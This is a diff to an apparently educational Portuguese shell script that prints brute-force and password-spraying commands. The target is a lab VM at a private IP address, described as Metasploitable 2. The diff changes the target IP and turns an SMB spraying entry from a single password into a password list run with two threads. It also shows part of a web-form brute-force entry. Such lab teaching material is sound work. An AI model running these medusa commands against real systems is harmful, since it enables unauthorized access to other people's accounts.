@@ -12,7 +12,7 @@
 
 set -euo pipefail
 
-ALVO="192.168.56.20"          # IP da VM alvo (ex.: Metasploitable 2)
+ALVO="192.168.56.101"         # IP da VM alvo (ex.: Metasploitable 2)
 USUARIOS="wordlists/usuarios.txt"
 SENHAS="wordlists/senhas.txt"
 
@@ -34,8 +34,8 @@ cat <<EOF
            -m FORM:"username=^USER^&password=^PASS^&Login=Login" \\
            -m DENY-SIGNAL:"Username and/or password incorrect"
 
-[3] Password spraying SMB (uma senha, vários usuários)
-    medusa -h ${ALVO} -U ${USUARIOS} -p "senha123" -M smbnt
+[3] Password spraying SMB (lista curta de senhas comuns, vários usuários)
+    medusa -h ${ALVO} -U ${USUARIOS} -P ${SENHAS} -M smbnt -t 2
 
 =================================================================
  Lembre-se: o objetivo é entender o ataque PARA saber defender.
